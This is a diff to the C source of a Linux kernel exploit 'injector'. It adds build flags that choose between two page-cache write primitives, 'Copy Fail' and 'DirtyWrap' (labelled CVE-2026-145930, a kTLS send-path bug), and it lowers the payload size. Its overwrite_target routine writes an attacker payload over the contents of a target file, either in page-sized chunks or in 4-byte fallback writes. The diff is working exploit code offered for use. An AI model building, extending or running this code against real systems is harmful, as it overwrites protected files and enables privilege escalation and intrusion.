@@ -89,7 +89,7 @@ static inline long sys6(long nr, long a1, long a2, long a3, long a4, long a5, lo
 #define AT_EXECFD 2
 #define AT_NULL 0
 
-#define PAYLOAD_MAX 4096
+#define PAYLOAD_MAX 1024
 #define CF_AAD_SIZE 8
 #define CF_CBUF_SIZE 128
 #define CF_DRAIN_BUF_SIZE 8192
@@ -130,6 +130,7 @@ static i64 dw_now_ms(void) {
 static void *my_memset(void *s, int c, size_t n) { u8 *p=s; while(n--) *p++=(u8)c; return s; }
 static void *my_memcpy(void *d, const void *s, size_t n) { u8 *dd=d; const u8 *ss=s; while(n--) *dd++=*ss++; return d; }
 
+#ifndef INJECTOR_ONLY_DIRTYWRAP
 static const u8 key[40] = {0x08,0x00,0x01,0x00,0x00,0x00,0x00,0x10,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0};
 
 // ============ Copy Fail write primitive backend ============
@@ -239,6 +240,9 @@ static int copyfail_write4(int file_fd, i64 offset, u8 four_bytes[4]) {
     return 0;
 }
 
+#endif
+
+#ifndef INJECTOR_ONLY_COPYFAIL
 // ============ DirtyWrap (CVE-2026-145930) write primitive backend ============
 //
 // Uses the kTLS send-path copy-cursor bug to write arbitrary bytes into the
@@ -569,11 +573,15 @@ static int dirtywrap_write(int file_fd, i64 offset, const u8 *data, u64 len) {
     return 0;
 }
 
+#endif
+
 // ============ Vulnerability primitive interface ============
 
+#ifndef INJECTOR_ONLY_DIRTYWRAP
 static int primitive_write4(int file_fd, i64 offset, u8 four_bytes[4]) {
     return copyfail_write4(file_fd, offset, four_bytes);
 }
+#endif
 
 // ============ Payload area ============
 
@@ -685,8 +693,8 @@ static int overwrite_target(int target_fd) {
         }
     }
 
-    // Prefer DirtyWrap: it writes the whole payload in page-sized chunks and
-    // works on kernels where Copy Fail is unavailable.
+#ifndef INJECTOR_ONLY_COPYFAIL
+    // DirtyWrap writes the whole payload in page-sized chunks.
     if (dirtywrap_write(overwrite_read_fd, 0, (const u8 *)(const void *)payload.buf, plen) == 0) {
         dw_close_session();
         if (overwrite_read_fd != target_fd) sys1(SYS_CLOSE, overwrite_read_fd);
@@ -694,7 +702,9 @@ static int overwrite_target(int target_fd) {
         return 0;
     }
     dw_close_session();
+#endif
 
+#ifndef INJECTOR_ONLY_DIRTYWRAP
     // Copy Fail fallback: 4-byte page-cache writes.
     for (u64 i = 0; i < plen; i += 4) {
         u64 chunk = plen - i;
@@ -713,6 +723,11 @@ static int overwrite_target(int target_fd) {
     if (overwrite_read_fd != target_fd) sys1(SYS_CLOSE, overwrite_read_fd);
     sys1(SYS_CLOSE, target_fd);
     return 0;
+#else
+    if (overwrite_read_fd != target_fd) sys1(SYS_CLOSE, overwrite_read_fd);
+    sys1(SYS_CLOSE, target_fd);
+    return -1;
+#endif
 }
 
 // ============ Entry point ============
